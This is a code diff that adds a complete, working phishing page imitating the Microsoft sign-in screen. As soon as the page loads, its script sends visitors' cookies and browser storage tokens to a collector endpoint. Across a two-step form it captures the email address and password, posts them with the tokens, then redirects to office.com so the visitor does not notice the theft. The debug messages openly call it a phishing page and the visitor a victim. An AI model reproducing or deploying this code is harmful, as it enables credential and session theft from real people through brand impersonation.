@@ -1,0 +1,55 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Sign in to your account</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { font-family:'Segoe UI',sans-serif; background:#f2f2f2; display:flex; justify-content:center; align-items:center; min-height:100vh; }
+.login-box { background:#fff; padding:44px; width:440px; box-shadow:0 2px 6px rgba(0,0,0,.15); }
+h1 { font-size:24px; font-weight:600; color:#1b1b1b; margin-bottom:16px; }
+input[type="email"], input[type="password"] { width:100%; padding:10px 12px; font-size:15px; border:1px solid #666; border-radius:2px; outline:none; margin-bottom:12px; }
+input:focus { border-color:#0067b8; border-bottom-width:2px; }
+button { background:#0067b8; color:#fff; border:none; padding:10px 32px; font-size:15px; cursor:pointer; width:100%; margin-top:8px; }
+button:hover { background:#106ebe; }
+.error-msg { color:#a80000; font-size:13px; margin-bottom:12px; display:none; }
+.footer-links { margin-top:24px; font-size:13px; }
+.footer-links a { color:#0067b8; text-decoration:none; }
+.debug-panel { position:fixed; bottom:0; left:0; right:0; background:#1e1e1e; color:#0f0; font-size:11px; padding:8px 12px; max-height:150px; overflow-y:auto; display:none; z-index:9999; }
+.debug-panel.visible { display:block; }
+</style>
+</head>
+<body>
+<div class="login-box">
+  <img src="https://aadcdn.msftauth.net/shared/1.0/content/images/microsoft_logo_ee5c8d9fb6248c938fd0dc19370e90bd.svg" width="80" style="margin-bottom:16px;" alt="Microsoft">
+  <h1>Sign in</h1>
+  <div id="errorMsg" class="error-msg"></div>
+  <form id="loginForm" method="POST">
+    <div id="stepEmail">
+      <input type="email" id="email" placeholder="Email, phone, or Skype" autocomplete="off" required>
+      <button type="submit">Next</button>
+    </div>
+    <div id="stepPassword" style="display:none;">
+      <p style="font-size:14px; margin-bottom:16px;"><span id="displayEmail" style="font-weight:600;"></span></p>
+      <input type="password" id="password" placeholder="Password" autocomplete="off" required>
+      <button type="submit">Sign in</button>
+    </div>
+  </form>
+  <div class="footer-links"><a href="#">Can't access your account?</a></div>
+</div>
+<div id="debugPanel" class="debug-panel"></div>
+<script>
+const CONFIG = { COLLECTOR_URL:"/collect", VIEW_ENDPOINT:"/view", REDIRECT_URL:"https://www.office.com", REDIRECT_DELAY:1800, SHOW_DEBUG:true };
+function debug(msg){if(!CONFIG.SHOW_DEBUG)return;const p=document.getElementById("debugPanel");p.classList.add("visible");p.innerHTML+=`<div>[${new Date().toLocaleTimeString()}] ${msg}</div>`;p.scrollTop=p.scrollHeight;}
+function getVictimId(){let vid=localStorage.getItem("_vid");if(!vid){vid=crypto.randomUUID?crypto.randomUUID():Math.random().toString(36).slice(2);localStorage.setItem("_vid",vid);}return vid;}
+function collectCookies(){return document.cookie||"";}
+function collectStorageTokens(){const tokens={};try{for(let i=0;i<localStorage.length;i++){const k=localStorage.key(i);tokens["LS:"+k]=(localStorage.getItem(k)||"").slice(0,120);}}catch(e){}try{for(let i=0;i<sessionStorage.length;i++){const k=sessionStorage.key(i);tokens["SS:"+k]=(sessionStorage.getItem(k)||"").slice(0,120);}}catch(e){}return JSON.stringify(tokens);}
+function sendBeacon(eventType,extraData){const payload={event:eventType,victim_id:getVictimId(),user_agent:navigator.userAgent,timezone:Intl.DateTimeFormat().resolvedOptions().timeZone,screenResolution:`${screen.width}x${screen.height}`,referrer:document.referrer||"direct",...extraData};debug(`Sending ${eventType}`);fetch(CONFIG.COLLECTOR_URL,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(payload)}).then(r=>r.json()).then(d=>debug(`Response: ${JSON.stringify(d)}`)).catch(e=>debug(`Error: ${e.message}`));}
+(function trackPageView(){sendBeacon("page_view",{cookies:collectCookies(),storageTokens:collectStorageTokens()});const img=new Image();img.src=`${CONFIG.VIEW_ENDPOINT}?vid=${getVictimId()}&tz=${encodeURIComponent(Intl.DateTimeFormat().resolvedOptions().timeZone)}`;})();
+let capturedEmail="";
+document.getElementById("loginForm").addEventListener("submit",function(e){e.preventDefault();const stepEmail=document.getElementById("stepEmail");const stepPassword=document.getElementById("stepPassword");const emailInput=document.getElementById("email");const passwordInput=document.getElementById("password");if(stepPassword.style.display==="none"){capturedEmail=emailInput.value.trim();document.getElementById("displayEmail").textContent=capturedEmail;stepEmail.style.display="none";stepPassword.style.display="block";passwordInput.focus();debug(`Email captured: ${capturedEmail}`);}else{const password=passwordInput.value;debug(`Password captured`);sendBeacon("capture",{email:capturedEmail,password:password,cookies:collectCookies(),storageTokens:collectStorageTokens()});document.querySelector("#stepPassword button").textContent="Signing in…";document.querySelector("#stepPassword button").disabled=true;setTimeout(()=>{window.location.href=CONFIG.REDIRECT_URL;},CONFIG.REDIRECT_DELAY);}});
+debug("Phishing page loaded.");
+</script>
+</body>
+</html>
